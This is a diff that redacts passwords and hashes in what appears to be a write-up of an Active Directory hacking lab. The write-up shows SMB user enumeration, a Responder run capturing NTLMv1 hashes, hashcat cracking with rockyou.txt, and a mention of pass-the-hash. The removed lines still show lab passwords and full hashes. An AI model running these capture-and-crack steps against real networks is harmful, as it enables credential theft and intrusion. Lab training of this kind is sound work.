@@ -51,7 +51,7 @@ SMB         192.168.56.11   445    WINTERFELL       brandon.stark               
 SMB         192.168.56.11   445    WINTERFELL       rickon.stark                  2026-11-18 19:06:43 0       Rickon Stark 
 SMB         192.168.56.11   445    WINTERFELL       hodor                         2026-11-18 19:07:19 0       Brainless Giant 
 SMB         192.168.56.11   445    WINTERFELL       jon.snow                      2026-11-18 19:07:04 0       Jon Snow 
-SMB         192.168.56.11   445    WINTERFELL       samwell.tarly                 2026-11-18 19:07:06 0       Samwell Tarly (Password : Heartsbane) 
+SMB         192.168.56.11   445    WINTERFELL       samwell.tarly                 2026-11-18 19:07:06 0       Samwell Tarly (Password : <PASSWORD>) 
 SMB         192.168.56.11   445    WINTERFELL       jeor.mormont                  2026-11-18 19:07:09 0       Jeor Mormont 
 SMB         192.168.56.11   445    WINTERFELL       sql_svc                       2026-11-18 19:07:11 0       sql service 
 SMB         192.168.56.11   445    WINTERFELL       [*] Enumerated 10 local users: NORTH
@@ -70,17 +70,17 @@ sudo responder -I eth0 -v
 
 [SMB] NTLMv1-SSP Client   : fe80::2c7f:e16f:1fea:6ce8
 [SMB] NTLMv1-SSP Username : NORTH\eddard.stark
-[SMB] NTLMv1-SSP Hash     : eddard.stark::NORTH:A60E568C7D65369900000000000000000000000000000000:4A76C95850A362A1F4E820DC966D67C36E56D031D4A51E36:713169a4a64c9deb                                                                                                                                                            
+[SMB] NTLMv1-SSP Hash     : eddard.stark::NORTH:A60E568C7D65369900000000000000000000000000000000:<REDACTED HASH>:713169a4a64c9deb                                                                                                                                                            
 [SMB] NTLMv1-SSP Client   : fe80::2c7f:e16f:1fea:6ce8
 [SMB] NTLMv1-SSP Username : NORTH\robb.stark
-[SMB] NTLMv1-SSP Hash     : robb.stark::NORTH:9255DF1418DA162600000000000000000000000000000000:A37F1B257799BFB6FCE85C49F42783CB90AF5409A8F61A05:76b110d56ef1020e
+[SMB] NTLMv1-SSP Hash     : robb.stark::NORTH:9255DF1418DA162600000000000000000000000000000000:<REDACTED HASH>:76b110d56ef1020e
 ```
 
 We catch 2 hashes for users robb.stark and eddard.stark and are able to crack one with hashcat using the popular rockyou.txt wordlist and mode 5500 for NetNTLMv1.
 
 ```bash
 └─$ hashcat -m 5500 --force -a 0 responder.hashes /usr/share/wordlists/rockyou.txt --show
-robb.stark::NORTH:7e42a11a5f179f4200000000000000000000000000000000:b8f32d37833104ddaecb0acdc9e4c500ff8eae25362ba82d:374ec9071a711d7e:sexywolfy
+robb.stark::NORTH:7e42a11a5f179f4200000000000000000000000000000000:<REDACTED HASH>:374ec9071a711d7e:<PASSWORD>
 ```
 The hash for eddard.stark could not be cracked with this wordlist. We could always try others but the hash itself is good enough to be used for Pass-The-Hash attacks as well.
 
